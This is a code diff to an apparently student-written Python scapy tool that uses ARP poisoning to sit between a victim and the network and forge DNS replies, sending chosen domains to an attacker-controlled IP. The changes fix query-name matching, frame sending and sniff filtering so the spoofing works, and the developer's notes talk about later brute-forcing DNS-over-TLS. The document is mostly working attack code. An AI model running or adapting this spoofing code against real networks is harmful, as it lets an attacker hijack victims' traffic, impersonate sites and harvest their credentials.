@@ -4,7 +4,7 @@ from scapy.all import *
 
 import arp_poisoning
 
-# Here is a part of what i think during development. Those are just notes and they might 
+# Here is a part of what i think during development. Those are just notes and they might
 # not actually be correct. This is so that i dont forget what i was thinking
 #
 # At first glance I am a bit lot with how i should do this. A few problems:
@@ -47,14 +47,26 @@ import arp_poisoning
 # I made a good explanation of what i plan to do in the README.md of the project.
 # There i just forward the DoT packets without considering them. FOR NOW.
 # If i have more time i will implement the brute force but no guarentees.
+
+
+# Now i understand that the way i used to get the dns IP is not really good because
+# on systems with systemd it gives some loopback stub that isnt really the dns. Instead
+# now ask the OS directly for the ip with resolvectl dns.
 def dns_callback(
-    packet, ip_to_redirect_to, victim_IP, spoof_list, who_i_pretend_to_be_IP, victim_MAC, who_i_pretend_to_be_MAC,
+    packet,
+    ip_to_redirect_to,
+    victim_IP,
+    spoof_list,
+    who_i_pretend_to_be_IP,
+    victim_MAC,
+    who_i_pretend_to_be_MAC,
 ):
     if (
         packet.haslayer(DNS)
         and packet[DNS].qr == 0
         and packet[IP].src == victim_IP
-        and packet[DNS].qd.qname in spoof_list
+        # Actually the DNS queries are formatted with dot at the end to signify root dns
+        and packet[DNS].qd.qname.decode().rstrip('.') in spoof_list
     ):
         query = packet[DNS]
 
@@ -80,7 +92,8 @@ def dns_callback(
         packet[Ether].src = victim_MAC
         packet[Ether].dst = who_i_pretend_to_be_MAC
 
-        send(packet, verbose=False)
+        # Need to use sendp to not ignore that Ether layer.
+        sendp(packet, verbose=False)
         # TODO: redirect with impersonation
 
 
@@ -107,8 +120,10 @@ def dns_spoofing(dns_conf):
     )
     poisoner.start()
 
+    # Apparently this also sniffs the packets i send so i get an inf sniffing if packets
+    # I send so i need to handle it to not flood the network.
     sniff(
-        filter="udp port 53",
+        filter=f"udp port 53 and ether src {victim_MAC}",
         prn=lambda packet: dns_callback(
             packet,
             dns_conf["ip_to_redirect_to"],
@@ -116,6 +131,7 @@ def dns_spoofing(dns_conf):
             dns_conf["spoof_list"],
             dns_conf["who_i_pretend_to_be_IP"],
             dns_conf["victim_MAC"],
+            dns_conf["who_i_pretend_to_be_MAC"],
         ),
         store=0,
     )
